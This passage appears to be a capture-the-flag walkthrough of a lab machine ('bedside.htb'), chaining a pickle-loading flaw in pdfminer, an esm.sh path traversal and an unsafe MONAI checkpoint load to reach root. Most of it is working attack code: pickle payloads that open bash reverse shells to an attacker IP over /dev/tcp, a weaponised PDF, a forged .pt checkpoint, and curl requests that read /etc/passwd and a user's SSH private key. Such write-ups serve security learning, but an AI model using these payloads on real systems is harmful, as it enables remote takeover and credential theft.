+<div class="highlight-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> pickle, gzip, os</span><br><span class="line">LHOST = <span class="string">&quot;10.10.17.178&quot;</span></span><br><span class="line"><span class="keyword">class</span> <span class="title class_">Exploit</span>:</span><br><span class="line">    <span class="keyword">def</span> <span class="title function_">__reduce__</span>(<span class="params">self</span>):</span><br><span class="line">        cmd = <span class="string">f&quot;bash -c &#x27;bash -i &gt;&amp; /dev/tcp/<span class="subst">&#123;LHOST&#125;</span>/4444 0&gt;&amp;1&#x27;&quot;</span></span><br><span class="line">        <span class="keyword">return</span> (os.system, (cmd,))</span><br><span class="line"><span class="keyword">with</span> gzip.<span class="built_in">open</span>(<span class="string">&#x27;malicious.pickle.gz&#x27;</span>, <span class="string">&#x27;wb&#x27;</span>) <span class="keyword">as</span> f:</span><br><span class="line">    f.write(pickle.dumps(Exploit()))</span><br></pre></td></tr></table></figure></div>
+
+<p><strong>Payload 2 — the trigger PDF.</strong> A minimal but valid one-page PDF whose single font is a Type0 font. The whole trick is the <code>/Encoding</code>: we set it to the <strong>absolute path</strong> where our pickle will land (minus the <code>.pickle.gz</code> suffix pdfminer appends), writing every byte of that path as a PDF <code>#XX</code> name-escape so pdfminer resolves the literal filesystem path instead of treating it as a standard encoding name:</p>
+<div class="highlight-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">target = <span class="string">&quot;/var/www/research.bedside.htb/uploads/malicious&quot;</span></span><br><span class="line">enc = <span class="string">&quot;/&quot;</span> + <span class="string">&quot;&quot;</span>.join(<span class="string">&quot;#%02X&quot;</span> % b <span class="keyword">for</span> b <span class="keyword">in</span> target.encode())</span><br><span class="line"><span class="comment"># objects 1-4 = a normal one-page PDF; object 5 is the weaponised font:</span></span><br><span class="line">objects[<span class="number">5</span>] = (<span class="string">&quot;&lt;&lt; /Type /Font /Subtype /Type0 /BaseFont /Font-Identity-H &quot;</span></span><br><span class="line">              <span class="string">&quot;/Encoding &quot;</span> + enc + <span class="string">&quot; /DescendantFonts [6 0 R] &gt;&gt;&quot;</span>).encode()</span><br><span class="line">objects[<span class="number">6</span>] = (<span class="string">b&quot;&lt;&lt; /Type /Font /Subtype /CIDFontType2 /BaseFont /Font-Identity-H &quot;</span></span><br><span class="line">              <span class="string">b&quot;/CIDSystemInfo &lt;&lt; /Registry (Adobe) /Ordering (Identity) /Supplement 0 &gt;&gt; /DW 1000 &gt;&gt;&quot;</span>)</span><br></pre></td></tr></table></figure></div>
+
+<p>Build both:</p>
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">[+] malicious.pickle.gz written 113 bytes</span><br><span class="line">[+] malicious.pdf written; /Encoding = /#2F#76#61#72#2F#77#77#77#2F#72#65#73#65...</span><br></pre></td></tr></table></figure></div>
+
+<p>Listener up on our box:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nc -lvnp 4444</span><br></pre></td></tr></table></figure></div>
+
+<p>We upload the pickle <strong>first</strong>, and verify it actually landed in the web root before bothering with the trigger, because the whole exploit depends on that absolute path existing:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">curl -s -X POST http://research.bedside.htb/ -F <span class="string">&quot;uploadFile=@malicious.pickle.gz;type=application/gzip&quot;</span></span><br><span class="line">curl -s -o /dev/null -w <span class="string">&quot;pickle HTTP=%&#123;http_code&#125;\n&quot;</span> http://research.bedside.htb/uploads/malicious.pickle.gz</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">&lt;div class=&quot;message&quot;&gt;File uploaded successfully: malicious.pickle.gz&lt;/div&gt;</span><br><span class="line">pickle HTTP=200</span><br></pre></td></tr></table></figure></div>
+
+<p><code>HTTP 200</code> on <code>/uploads/malicious.pickle.gz</code> confirms the file is exactly where our PDF’s <code>/Encoding</code> points. Now upload the trigger PDF:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl -s -X POST http://research.bedside.htb/ -F <span class="string">&quot;uploadFile=@malicious.pdf;type=application/pdf&quot;</span></span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">&lt;div class=&quot;message&quot;&gt;File uploaded successfully: malicious.pdf&lt;/div&gt;</span><br></pre></td></tr></table></figure></div>
+
+<p>A few seconds later a background watcher on the box sweeps the uploads directory, runs <code>pdf2txt.py</code> on each PDF (which invokes pdfminer), and the listener catches the shell:</p>
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">Listening on 0.0.0.0 4444</span><br><span class="line">Connection received on 10.129.52.177 34892</span><br><span class="line">datawrangler@data-wrangler:/app$ id</span><br><span class="line">uid=988(datawrangler) gid=1001(dataops) groups=1001(dataops)</span><br><span class="line">datawrangler@data-wrangler:/app$ hostname</span><br><span class="line">data-wrangler</span><br></pre></td></tr></table></figure></div>
+
+<p>Shell as <code>datawrangler</code>. But notice the hostname, <strong><code>data-wrangler</code></strong> and not <code>bedside</code>, plus the tidy low uid. This is a <strong>container</strong>, not the host, which reframes everything: the user flag and our next pivot are almost certainly <em>outside</em> this container.</p>
+<h2 id="Container-Enumeration"><a href="#Container-Enumeration" class="headerlink" title="Container Enumeration"></a>Container Enumeration</h2><p>The <code>/app</code> directory holds the very watcher that just executed our payload:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">datawrangler@data-wrangler:/app$ <span class="built_in">ls</span> -la /app</span><br><span class="line">-rw-rw-r-- 1 root root 2191 Nov 10  2025 pdf_watcher.py</span><br><span class="line">-rw-rw-r-- 1 root root   23 Nov  9  2025 requirements.txt</span><br><span class="line">datawrangler@data-wrangler:/app$ <span class="built_in">cat</span> /app/pdf_watcher.py</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><span class="line">UPLOAD_DIR = <span class="string">&quot;/var/www/research.bedside.htb/uploads&quot;</span></span><br><span class="line">OUTPUT_DIR = <span class="string">&quot;/datastore/staging&quot;</span></span><br><span class="line">...</span><br><span class="line"><span class="keyword">def</span> <span class="title function_">process_pdf</span>(<span class="params">pdf_path, randomized_name</span>):</span><br><span class="line">    filename = os.path.basename(pdf_path)</span><br><span class="line">    <span class="comment"># rejects filenames with .. / leading dash, control chars, symlinks, non-regular files</span></span><br><span class="line">    ...</span><br><span class="line">    subprocess.run([<span class="string">&quot;pdf2txt.py&quot;</span>, pdf_path, <span class="string">&quot;-o&quot;</span>, output_file], timeout=TIMEOUT, check=<span class="literal">True</span>)</span><br><span class="line"><span class="keyword">def</span> <span class="title function_">main</span>():</span><br><span class="line">    <span class="keyword">while</span> <span class="literal">True</span>:</span><br><span class="line">        pdf_files = glob.glob(os.path.join(UPLOAD_DIR, <span class="string">&quot;*.pdf&quot;</span>))</span><br><span class="line">        <span class="keyword">for</span> pdf_path <span class="keyword">in</span> pdf_files:</span><br><span class="line">            process_pdf(pdf_path, <span class="built_in">str</span>(uuid.uuid4()))</span><br><span class="line">        time.sleep(SLEEP_INTERVAL)   <span class="comment"># 30s</span></span><br></pre></td></tr></table></figure></div>
+
+<p>This is exactly the mechanism that gave us the shell: an infinite loop that globs uploaded PDFs and runs <code>pdf2txt.py</code> on each. It even <em>tries</em> to be careful (rejecting <code>..</code>, symlinks, non-regular files), but that’s all irrelevant because the code execution happens <em>inside pdfminer while it does its normal job</em>, not through the filename. It also points out two paths that matter later: <code>/datastore/staging</code> and <code>/datastore/</code> generally.</p>
+<p>Now back to that <code>filtered</code> port 3000 from the first nmap. Inside the container, localhost is a different world:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">datawrangler@data-wrangler:/app$ curl -s -m5 http://127.0.0.1:3000/ | <span class="built_in">head</span></span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Html"><figure class="iseeu highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;!DOCTYPE <span class="keyword">html</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">title</span>&gt;</span>Bedside Clinic - Image Viewer<span class="tag">&lt;/<span class="name">title</span>&gt;</span></span><br><span class="line">...</span><br></pre></td></tr></table></figure></div>
+
+<p>There’s the internal service nmap couldn’t reach: an <strong>Image Viewer</strong> web app on 3000. This is the payoff of noticing <code>filtered</code> earlier, the service existed all along, just bound where only a local process could see it, and now we’re that local process.</p>
+<h2 id="Lateral-Movement-CVE-2025-59341-esm-sh-LFI"><a href="#Lateral-Movement-CVE-2025-59341-esm-sh-LFI" class="headerlink" title="Lateral Movement - CVE-2025-59341 (esm.sh LFI)"></a>Lateral Movement - CVE-2025-59341 (esm.sh LFI)</h2><p>The viewer is a React app served by <strong><code>esm.sh</code></strong>, the no-build content-delivery tool, which shipped its own 2025 vulnerability, <a class="link"   target="_blank" rel="noopener" href="https://app.opencve.io/cve/CVE-2025-59341" >CVE-2025-59341 <i class="fa-regular fa-arrow-up-right-from-square fa-sm"></i></a>: a Local File Inclusion in its URL handling, a path traversal that makes the server read and return arbitrary files from the host it runs on. The key is <code>curl --path-as-is</code>, which stops curl from normalising <code>../</code> away on the client side so the <em>server</em> is the one that does the traversal:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">datawrangler@data-wrangler:/app$ curl -s --path-as-is <span class="string">&#x27;http://127.0.0.1:3000/../../../../../../etc/passwd&#x27;</span></span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line">root:x:0:0:root:/root:/bin/bash</span><br><span class="line">daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin</span><br><span class="line">...</span><br><span class="line">www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin</span><br><span class="line">sshd:x:989:65534:sshd user:/run/sshd:/usr/sbin/nologin</span><br><span class="line">developer:x:1000:1000:developer,,,:/home/developer:/bin/bash</span><br><span class="line">datawrangler:x:988:1001::/home/datawrangler:/bin/sh</span><br><span class="line">_laurel:x:987:987::/var/log/laurel:/bin/false</span><br><span class="line">polkitd:x:986:986:User for polkitd:/:/usr/sbin/nologin</span><br></pre></td></tr></table></figure></div>
+
+<p>The LFI works, and two things stand out. First, there’s a real user <strong><code>developer</code> (uid 1000) with <code>/bin/bash</code></strong>, the obvious next identity. Second, and more subtly, this <code>/etc/passwd</code> contains <code>developer</code>, <code>polkitd</code> and <code>_laurel</code> (an auditd log processor), none of which belong to our minimal container, so <strong>the LFI is reading the host filesystem, not the container’s</strong>. That means this viewer is our window straight onto the host, and <code>developer</code>‘s files are one request away.</p>
+<p>A user with a bash shell and a home directory almost always has an SSH key worth having. We go straight for <code>id_rsa</code> and grab the user flag while we’re at it:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">curl -s --path-as-is <span class="string">&#x27;http://127.0.0.1:3000/../../../../../../home/developer/.ssh/id_rsa&#x27;</span></span><br><span class="line">curl -s --path-as-is <span class="string">&#x27;http://127.0.0.1:3000/../../../../../../home/developer/user.txt&#x27;</span></span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line">-----BEGIN OPENSSH PRIVATE KEY-----</span><br><span class="line">b3BlbnNzaC1rZXktdjEAAAAABG5vbmUAAAAEbm9uZQAAAAAAAAABAAAAMwAAAAtzc2gtZW</span><br><span class="line">QyNTUxOQAAACAif7DtVQ9X236vlEhd0VzSJ0ZJVzyrwAb7zT5IOZotAAAAAJj05ixK9OYs</span><br><span class="line">SgAAAAtzc2gtZWQyNTUxOQAAACAif7DtVQ9X236vlEhd0VzSJ0ZJVzyrwAb7zT5IOZotAA</span><br><span class="line">AAAEBySF+9afvOfxLBTbYWcyNm7zOrsXrKdvfkg/vvFZaiwiJ/sO1VD1fbfq+USF3RXNIn</span><br><span class="line">RklXPKvABvvNPkg5mi0AAAAAEWRldmVsb3BlckBiZWRzaWRlAQIDBA==</span><br><span class="line">-----END OPENSSH PRIVATE KEY-----</span><br><span class="line"></span><br><span class="line">ddaf35526716bf2eb287beb6cc7d0025</span><br></pre></td></tr></table></figure></div>
+
+<p>Save the key with correct perms and SSH into the <strong>host</strong> as developer:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">chmod</span> 600 dev_id_rsa</span><br><span class="line">ssh -i dev_id_rsa developer@10.129.52.177</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">developer@bedside:~$ id</span><br><span class="line">uid=1000(developer) gid=1000(developer) groups=1000(developer),100(users)</span><br><span class="line">developer@bedside:~$ hostname</span><br><span class="line">bedside</span><br><span class="line">developer@bedside:~$ cat user.txt</span><br><span class="line">ddaf35526716bf2eb287beb6cc7d0025</span><br></pre></td></tr></table></figure></div>
+
+<p>Hostname <code>bedside</code> this time, so we’re on the actual host now, not the container.</p>
+<h2 id="Privilege-Escalation-CVE-2025-58756-MONAI-torch-load-pickle-RCE"><a href="#Privilege-Escalation-CVE-2025-58756-MONAI-torch-load-pickle-RCE" class="headerlink" title="Privilege Escalation - CVE-2025-58756 (MONAI torch.load pickle RCE)"></a>Privilege Escalation - CVE-2025-58756 (MONAI torch.load pickle RCE)</h2><p>First thing on any new user, what can we run as root?</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">developer@bedside:~$ sudo -l</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">Matching Defaults entries for developer on bedside:</span><br><span class="line">    env_reset, mail_badpass, secure_path=..., use_pty</span><br><span class="line"></span><br><span class="line">User developer may run the following commands on bedside:</span><br><span class="line">    (ALL) NOPASSWD: /usr/bin/python3 /opt/trainer/bedside_trainer.py</span><br></pre></td></tr></table></figure></div>
+
+<p>One NOPASSWD rule, an exact command with <strong>no arguments allowed</strong>: we can run one specific MONAI training script as root but can’t pass flags to it. So whatever makes this exploitable has to live in <em>data the script reads</em>, not in arguments. Read it:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">developer@bedside:~$ <span class="built_in">cat</span> /opt/trainer/bedside_trainer.py</span><br></pre></td></tr></table></figure></div>
+
+<p>The whole file is a MONAI training loop, but the part that matters is checkpoint resumption:</p>
+<div class="highlight-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br></pre></td><td class="code"><pre><span class="line">DATASTORE_ROOT = Path(<span class="string">&quot;/datastore&quot;</span>)</span><br><span class="line">CHECKPOINT_DIR = DATASTORE_ROOT / <span class="string">&quot;checkpoints&quot;</span></span><br><span class="line">PROCESSED_DIR  = DATASTORE_ROOT / <span class="string">&quot;processed&quot;</span></span><br><span class="line">STAGING_DIR    = DATASTORE_ROOT / <span class="string">&quot;staging&quot;</span></span><br><span class="line">...</span><br><span class="line"><span class="keyword">def</span> <span class="title function_">find_latest_checkpoint</span>(<span class="params">checkpoint_dir: Path</span>):</span><br><span class="line">    ckpts = <span class="built_in">sorted</span>(checkpoint_dir.glob(<span class="string">&quot;*.pt&quot;</span>), key=os.path.getmtime)</span><br><span class="line">    <span class="keyword">return</span> ckpts[-<span class="number">1</span>] <span class="keyword">if</span> ckpts <span class="keyword">else</span> <span class="literal">None</span>          <span class="comment"># &lt;-- newest *.pt by mtime</span></span><br><span class="line">...</span><br><span class="line"><span class="keyword">def</span> <span class="title function_">main</span>():</span><br><span class="line">    dataloader, n_data = prepare_dataloader_from_processed(PROCESSED_DIR, BATCH_SIZE)</span><br><span class="line">    <span class="keyword">if</span> n_data == <span class="number">0</span>:</span><br><span class="line">        promoted = conservative_promote_from_staging(STAGING_DIR, PROCESSED_DIR, ...)</span><br><span class="line">        ...</span><br><span class="line">        <span class="keyword">else</span>:</span><br><span class="line">            logger.warning(<span class="string">&quot;No data available to train. Exiting.&quot;</span>)</span><br><span class="line">            <span class="keyword">return</span>                                <span class="comment"># &lt;-- bails if there&#x27;s no real image</span></span><br><span class="line">    model = build_model(dataloader).to(DEVICE)    <span class="comment"># calls next(iter(dataloader)) -&gt; must DECODE an image</span></span><br><span class="line">    ...</span><br><span class="line">    latest_ckpt = find_latest_checkpoint(CHECKPOINT_DIR)</span><br><span class="line">    <span class="keyword">if</span> latest_ckpt:</span><br><span class="line">        loader = CheckpointLoader(load_path=<span class="built_in">str</span>(latest_ckpt),</span><br><span class="line">                                  load_dict=&#123;<span class="string">&quot;model&quot;</span>: model, <span class="string">&quot;optimizer&quot;</span>: optimizer&#125;, ...)</span><br><span class="line">        loader(engine)                            <span class="comment"># &lt;-- MONAI CheckpointLoader -&gt; torch.load()</span></span><br></pre></td></tr></table></figure></div>
+
+<p>MONAI’s <code>CheckpointLoader</code> calls <code>torch.load()</code> on the <strong>newest <code>*.pt</code></strong> in <code>/datastore/checkpoints</code>, and <code>torch.load()</code> is pickle under the hood, which is <a class="link"   target="_blank" rel="noopener" href="https://app.opencve.io/cve/CVE-2025-58756" >CVE-2025-58756 <i class="fa-regular fa-arrow-up-right-from-square fa-sm"></i></a>, MONAI’s insecure checkpoint loading. If we drop a malicious <code>.pt</code> there, <code>torch.load</code> unpickles it as root.</p>
+<p>Reading the script carefully also tells us the <strong>two preconditions</strong> we have to satisfy first, or it exits before ever reaching the vulnerable line:</p>
+<ol>
+<li>It needs at least one <em>loadable</em> image in <code>/datastore/processed</code>. Not just a file that exists, <code>build_model()</code> does <code>next(iter(dataloader))</code>, so MONAI’s <code>LoadImaged</code> has to actually <strong>decode</strong> it. We need a genuinely valid image.</li>
+<li>It loads the <em>newest</em> <code>.pt</code> by mtime, so ours just has to be the most recently written checkpoint.</li>
+</ol>
+<p>We confirm the torch&#x2F;monai versions, because the CVE depends on <code>torch.load</code> defaulting to unsafe (pre-2.6) behaviour:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">developer@bedside:~$ python3 -c <span class="string">&quot;import torch, monai; print(torch.__version__, monai.__version__)&quot;</span></span><br><span class="line">2.5.0+cpu 1.5.0</span><br></pre></td></tr></table></figure></div>
+
+<p>torch <strong>2.5.0</strong> predates the 2.6 change that flipped <code>weights_only</code> to <code>True</code> by default, so <code>torch.load</code> will happily unpickle arbitrary objects. But now the snag, can developer even write to the checkpoint dir?</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">developer@bedside:~$ <span class="built_in">ls</span> -la /datastore</span><br><span class="line"><span class="built_in">ls</span>: cannot open directory <span class="string">&#x27;/datastore&#x27;</span>: Permission denied</span><br></pre></td></tr></table></figure></div>
+
+<p>developer can’t even list <code>/datastore</code>. This is where the earlier discovery that <code>datawrangler</code> is a container sharing this volume pays off. We check the same directory from our container shell:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">datawrangler@data-wrangler:/app$ <span class="built_in">ls</span> -la /datastore</span><br><span class="line">drwxrwx--- 8 datawrangler dataops 4096 ...  .</span><br><span class="line">drwxrwx--- 2 datawrangler dataops 4096 ...  checkpoints</span><br><span class="line">drwxrwx--- 2 datawrangler dataops 4096 ...  processed</span><br><span class="line">drwxrwx--- 2 datawrangler dataops 4096 ...  staging</span><br></pre></td></tr></table></figure></div>
+
+<p>The container’s <code>datawrangler</code> <strong>owns</strong> <code>/datastore</code> and everything in it (mode <code>770</code>, owner <code>datawrangler:dataops</code>). So <code>/datastore</code> is a volume mounted into both the container and the host: the host’s root-run trainer reads from it, and the container’s <code>datawrangler</code> writes to it. That’s the whole privesc split, <strong>stage the malicious files from the container, then trigger the root trainer from the developer host shell.</strong></p>
+<p>We need two files, both written from <code>datawrangler</code>: a malicious checkpoint and a real image. A <code>.pt</code> is just a zip archive containing <code>archive/data.pkl</code>, so we forge one with the standard library, no torch needed inside the container. And we generate a genuine 64×64 grayscale PNG by hand (pure <code>struct</code>&#x2F;<code>zlib</code>) so MONAI’s <code>LoadImaged</code> actually decodes it and the script doesn’t bail at precondition 1:</p>
+<div class="highlight-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> pickle, zipfile, io, os, struct, zlib</span><br><span class="line">LHOST = <span class="string">&quot;10.10.17.178&quot;</span>; LPORT = <span class="number">4445</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 1) malicious checkpoint: pickle __reduce__ -&gt; reverse shell</span></span><br><span class="line"><span class="keyword">class</span> <span class="title class_">RCE</span>:</span><br><span class="line">    <span class="keyword">def</span> <span class="title function_">__reduce__</span>(<span class="params">self</span>):</span><br><span class="line">        <span class="keyword">return</span> (os.system, (<span class="string">f&quot;bash -c &#x27;bash -i &gt;&amp; /dev/tcp/<span class="subst">&#123;LHOST&#125;</span>/<span class="subst">&#123;LPORT&#125;</span> 0&gt;&amp;1&#x27;&quot;</span>,))</span><br><span class="line">pk = pickle.dumps(&#123;<span class="string">&quot;epoch&quot;</span>: <span class="number">9999</span>, <span class="string">&quot;model&quot;</span>: RCE(), <span class="string">&quot;optimizer&quot;</span>: RCE()&#125;, protocol=<span class="number">2</span>)</span><br><span class="line">buf = io.BytesIO()</span><br><span class="line"><span class="keyword">with</span> zipfile.ZipFile(buf, <span class="string">&#x27;w&#x27;</span>, zipfile.ZIP_DEFLATED) <span class="keyword">as</span> zf:</span><br><span class="line">    zf.writestr(<span class="string">&#x27;archive/data.pkl&#x27;</span>, pk)</span><br><span class="line">    zf.writestr(<span class="string">&#x27;archive/.format_version&#x27;</span>, <span class="string">b&#x27;1&#x27;</span>); zf.writestr(<span class="string">&#x27;archive/byteorder&#x27;</span>, <span class="string">b&#x27;little&#x27;</span>)</span><br><span class="line">    zf.writestr(<span class="string">&#x27;archive/version&#x27;</span>, <span class="string">b&#x27;3&#x27;</span>); zf.writestr(<span class="string">&#x27;archive/.data/serialization_id&#x27;</span>, <span class="string">b&#x27;0&#x27;</span>)</span><br><span class="line"><span class="built_in">open</span>(<span class="string">&#x27;/datastore/checkpoints/aaa_evil.pt&#x27;</span>, <span class="string">&#x27;wb&#x27;</span>).write(buf.getvalue())</span><br><span class="line"></span><br><span class="line"><span class="comment"># 2) a genuinely valid PNG so LoadImaged succeeds</span></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">png</span>(<span class="params">w, h</span>):</span><br><span class="line">    raw = <span class="string">b&#x27;&#x27;</span>.join(<span class="string">b&#x27;\x00&#x27;</span> + <span class="built_in">bytes</span>((x*<span class="number">4</span> ^ y*<span class="number">4</span>) &amp; <span class="number">0xff</span> <span class="keyword">for</span> x <span class="keyword">in</span> <span class="built_in">range</span>(w)) <span class="keyword">for</span> y <span class="keyword">in</span> <span class="built_in">range</span>(h))</span><br><span class="line">    <span class="keyword">def</span> <span class="title function_">chunk</span>(<span class="params">t, d</span>):</span><br><span class="line">        <span class="keyword">return</span> struct.pack(<span class="string">&#x27;&gt;I&#x27;</span>, <span class="built_in">len</span>(d)) + t + d + struct.pack(<span class="string">&#x27;&gt;I&#x27;</span>, zlib.crc32(t+d) &amp; <span class="number">0xffffffff</span>)</span><br><span class="line">    ihdr = struct.pack(<span class="string">&#x27;&gt;IIBBBBB&#x27;</span>, w, h, <span class="number">8</span>, <span class="number">0</span>, <span class="number">0</span>, <span class="number">0</span>, <span class="number">0</span>)</span><br><span class="line">    <span class="keyword">return</span> <span class="string">b&#x27;\x89PNG\r\n\x1a\n&#x27;</span> + chunk(<span class="string">b&#x27;IHDR&#x27;</span>, ihdr) + chunk(<span class="string">b&#x27;IDAT&#x27;</span>, zlib.compress(raw)) + chunk(<span class="string">b&#x27;IEND&#x27;</span>, <span class="string">b&#x27;&#x27;</span>)</span><br><span class="line"><span class="built_in">open</span>(<span class="string">&#x27;/datastore/processed/valid.png&#x27;</span>, <span class="string">&#x27;wb&#x27;</span>).write(png(<span class="number">64</span>, <span class="number">64</span>))</span><br></pre></td></tr></table></figure></div>
+
+<p>Run it in the container and confirm both files are in place:</p>
